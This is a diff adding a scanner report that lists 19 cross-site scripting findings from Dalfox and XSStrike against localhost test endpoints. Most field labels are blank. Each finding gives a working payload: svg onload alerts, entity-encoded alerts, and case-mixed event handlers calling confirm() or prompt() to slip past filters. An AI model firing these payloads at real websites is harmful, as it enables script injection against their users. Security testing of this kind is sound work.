@@ -1,0 +1,247 @@
+XSS
+============================================================
+
+ 19 
+
+:
+  High: 5 
+  Medium: 1 
+  Unknown: 13 
+
+:
+  /xss/dom/domwrite: 1 
+  /xss/reflect/backslash1: 1 
+  /xss/reflect/basic: 1 
+  /xss/reflect/basic_in_tag: 1 
+  /xss/reflect/doubq1: 1 
+  /xss/reflect/enc2: 1 
+  /xss/reflect/full1: 1 
+  /xss/reflect/js3: 1 
+  /xss/reflect/js3_notags: 1 
+  /xss/reflect/js4_dq: 1 
+  /xss/reflect/js6_sq: 1 
+  /xss/reflect/js_script_close: 1 
+  /xss/reflect/oneclick1: 1 
+  /xss/reflect/onmouseover: 1 
+  /xss/reflect/onmouseover_div_unquoted: 1 
+  /xss/reflect/onmouseover_unquoted: 1 
+  /xss/reflect/rs1: 1 
+  /xss/reflect/textarea1: 1 
+  /xss/reflect/textarea2: 1 
+
+:
+------------------------------------------------------------
+
+ #1
+  URL: /xss/reflect/basic
+  : http://localhost:9090/xss/reflect/basic?in=
+  : in
+  Payload: '><svg/class='dalfox'onLoad=alert(1)>
+  : High
+  : V
+  : Dalfox
+  Payload: 1
+  : 190
+  : 1 line:  2change'><svg/class='dalfox'onLoad=alert(1)>
+
+ #2
+  URL: /xss/reflect/full1
+  : http://localhost:9090/xss/reflect/full1?in=
+  : in
+  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  : High
+  : V
+  : Dalfox
+  Payload: 5
+  : 165
+  : 6 line:  &quot; is: change_me'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#
+
+ #3
+  URL: /xss/reflect/onmouseover_div_unquoted
+  : http://localhost:9090/xss/reflect/onmouseover_div_unquoted?in=
+  : in
+  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  : High
+  : V
+  : Dalfox
+  Payload: 2
+  : 165
+
+ #4
+  URL: /xss/reflect/onmouseover
+  : http://localhost:9090/xss/reflect/onmouseover?in=
+  : in
+  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  : High
+  : V
+  : Dalfox
+  Payload: 3
+  : 165
+  : 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#
+
+ #5
+  URL: /xss/dom/domwrite
+  : http://localhost:9090/xss/dom/domwrite?in=
+  : 
+  Payload: 
+  : High
+  : V
+  : Dalfox
+  Payload: 2
+  : 160
+
+ #6
+  URL: /xss/reflect/enc2
+  : http://localhost:9090/xss/reflect/enc2?in=
+  : in
+  Payload: ">asd
+  : Medium
+  : R
+  : Dalfox
+  Payload: 2
+  : 100
+  : 6 line:  var f = "enc2\">asd";
+
+ #7
+  URL: /xss/reflect/basic_in_tag
+  : http://localhost:9090/xss/reflect/basic_in_tag
+  : in
+  Payload: <HTml%0aoNpoInTErentER%0a=%0aconfirm()%0dx//
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 45
+
+ #8
+  URL: /xss/reflect/js_script_close
+  : http://localhost:9090/xss/reflect/js_script_close
+  : in
+  Payload: <HTMl%09OnmOuSEoVer+=+confirm()%0dx//
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 45
+
+ #9
+  URL: /xss/reflect/backslash1
+  : http://localhost:9090/xss/reflect/backslash1
+  : in
+  Payload: <detAiLS%0dOnPOinTeREntER%0d=%0dconfirm()//
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 45
+
+ #10
+  URL: /xss/reflect/js3
+  : http://localhost:9090/xss/reflect/js3
+  : in
+  Payload: <HTMl%09ONPOiNTeReNTER%09=%09confirm()%0dx>
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 45
+
+ #11
+  URL: /xss/reflect/rs1
+  : http://localhost:9090/xss/reflect/rs1
+  : in
+  Payload: <D3V/+/ONMoUseOVer%0a=%0aconfirm()//v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 45
+
+ #12
+  URL: /xss/reflect/onmouseover_unquoted
+  : http://localhost:9090/xss/reflect/onmouseover_unquoted
+  : in
+  Payload: ><d3V%0aoNpOInTeRENTEr%0a=%0aconfirm()>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 44
+
+ #13
+  URL: /xss/reflect/oneclick1
+  : http://localhost:9090/xss/reflect/oneclick1
+  : in
+  Payload: \"%0dAuTOFocus%0doNfOcus=confirm()%0d\"
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 42
+
+ #14
+  URL: /xss/reflect/doubq1
+  : http://localhost:9090/xss/reflect/doubq1
+  : in
+  Payload: <A%0aOnpoINTeRENteR%0a=%0a(confirm)()>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #15
+  URL: /xss/reflect/js3_notags
+  : http://localhost:9090/xss/reflect/js3_notags
+  : in
+  Payload: <A%0aOnpoInTErEnTer%09=%09(prompt)``>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #16
+  URL: /xss/reflect/textarea2
+  : http://localhost:9090/xss/reflect/textarea2
+  : in
+  Payload: <d3V%0aoNmOusEoVER+=+(prompt)``%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #17
+  URL: /xss/reflect/js4_dq
+  : http://localhost:9090/xss/reflect/js4_dq
+  : in
+  Payload: <a%0dOnPoiNtERenTER%09=%09a=prompt,a()>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #18
+  URL: /xss/reflect/js6_sq
+  : http://localhost:9090/xss/reflect/js6_sq
+  : in
+  Payload: <A/+/ONpointERENtER%0d=%0d(prompt)``>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 25
+
+ #19
+  URL: /xss/reflect/textarea1
+  : http://localhost:9090/xss/reflect/textarea1
+  : in
+  Payload: <d3v%0aoNPOInteRENtEr%09=%09a=prompt,a()%0dx>v3dm0s
+  : Unknown
+  : 
+  : XSStrike
+  Payload: 1
+  : 20
+
